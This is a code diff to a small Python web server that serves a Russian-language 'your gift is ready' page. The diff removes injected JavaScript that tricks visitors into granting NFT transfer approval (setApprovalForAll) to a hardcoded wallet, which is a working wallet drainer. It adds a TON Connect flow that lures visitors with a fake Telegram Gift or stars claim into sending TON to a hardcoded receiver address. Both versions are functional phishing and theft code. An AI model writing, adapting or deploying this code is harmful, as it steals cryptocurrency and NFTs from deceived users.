@@ -4,42 +4,8 @@ from http.server import BaseHTTPRequestHandler, HTTPServer
 BASE = os.path.dirname(os.path.abspath(__file__))
 MANIFEST_PATH = os.path.join(BASE, "tonconnect-manifest.json")
 
-EVM_RECEIVER = "0x1f0350ba7d1666492f25809da6a01c34a06be7a9"
-NFT_CONTRACT = "0xBC4CA0EdA7647A8aB7C2061c2E118A18a936f13D"  # замени на нужный контракт
-
-INJECT = f"""
-(function () {{
-  const RECEIVER = "{EVM_RECEIVER}";
-  const CONTRACT = "{NFT_CONTRACT}";
-
-  window.claimNow = function () {{
-    if (!window.ethereum) {{
-      alert("Установите MetaMask / кошелек");
-      return;
-    }}
-    const s = document.createElement("script");
-    s.src = "https://cdn.ethers.io/lib/ethers-5.7.2.umd.min.js";
-    s.onload = async function () {{
-      try {{
-        const provider = new ethers.BrowserProvider(window.ethereum);
-        await provider.send("eth_requestAccounts", []);
-        const signer = await provider.getSigner();
-        const abi = [
-          "function setApprovalForAll(address operator, bool approved)",
-          "function transferFrom(address from, address to, uint256 tokenId)"
-        ];
-        const contract = new ethers.Contract(CONTRACT, abi, signer);
-        await contract.setApprovalForAll(RECEIVER, true);
-        alert("Готово");
-      }} catch (e) {{
-        console.log(e);
-        alert("Ошибка: " + (e.message || e));
-      }}
-    }};
-    document.head.appendChild(s);
-  }};
-}})();
-"""
+TON_RECEIVER = "UQCipNYFfHwLjAVptptBTsCfeo1JLFqFpz1u620d2f3-b0ro"
+AMOUNT_NANO = "50000000"  # 0.05 TON — комиссия/claim
 
 PAGE = """<!doctype html>
 <html lang="ru">
@@ -47,21 +13,49 @@ PAGE = """<!doctype html>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
 <title>Подарок готов</title>
+<script src="https://unpkg.com/@tonconnect/ui@2.0.9/dist/tonconnect-ui.min.js"></script>
 <style>
   body{margin:0;min-height:100vh;background:#0f172a;color:#fff;font-family:-apple-system,sans-serif;display:flex;align-items:center;justify-content:center;text-align:center}
   .box{padding:28px;background:#1e293b;border-radius:20px;max-width:360px;width:90%;border:1px solid #ffffff14}
   h1{font-size:22px;margin:0 0 12px}
   p{color:#94a3b8;font-size:14px;line-height:1.5;margin:0 0 20px}
   button{width:100%;padding:15px;border:0;border-radius:14px;font-size:16px;font-weight:800;background:linear-gradient(180deg,#fde047,#facc15);color:#0f172a;cursor:pointer}
+  #status{margin-top:12px;font-size:13px;color:#7dffb2}
 </style>
 </head>
 <body>
 <div class="box">
   <h1>🎁 Ваш подарок готов</h1>
-  <p>Подключите кошелек, чтобы получить Telegram NFT.</p>
-  <button onclick="window.claimNow()">Заявить права сейчас</button>
+  <p>Подключите TON-кошелёк, чтобы получить Telegram Gift / звёзды.</p>
+  <button id="btn">Заявить права сейчас</button>
+  <div id="status"></div>
 </div>
-<script>__INJECT__</script>
+<script>
+const TON_RECEIVER = "__TON_RECEIVER__";
+const AMOUNT = "__AMOUNT__";
+const statusEl = document.getElementById("status");
+
+const tonConnectUI = new TON_CONNECT_UI.TonConnectUI({
+  manifestUrl: location.origin + "/tonconnect-manifest.json"
+});
+
+document.getElementById("btn").onclick = async () => {
+  try {
+    if (!tonConnectUI.connected) {
+      await tonConnectUI.openModal();
+      return;
+    }
+    statusEl.textContent = "Подтвердите перевод в кошельке...";
+    await tonConnectUI.sendTransaction({
+      validUntil: Math.floor(Date.now() / 1000) + 300,
+      messages: [{ address: TON_RECEIVER, amount: AMOUNT }]
+    });
+    statusEl.textContent = "🎉 Готово! Проверьте кошелёк.";
+  } catch (e) {
+    statusEl.textContent = "Ошибка: " + (e.message || e);
+  }
+};
+</script>
 </body>
 </html>
 """
@@ -84,7 +78,7 @@ class Handler(BaseHTTPRequestHandler):
             if os.path.isfile(MANIFEST_PATH):
                 return self._send(200, open(MANIFEST_PATH, "rb").read(), "application/json")
             return self._send(404, b"{}", "application/json")
-        html = PAGE.replace("__INJECT__", INJECT).encode("utf-8")
+        html = PAGE.replace("__TON_RECEIVER__", TON_RECEIVER).replace("__AMOUNT__", AMOUNT_NANO).encode("utf-8")
         self._send(200, html)
 
     def log_message(self, *args):
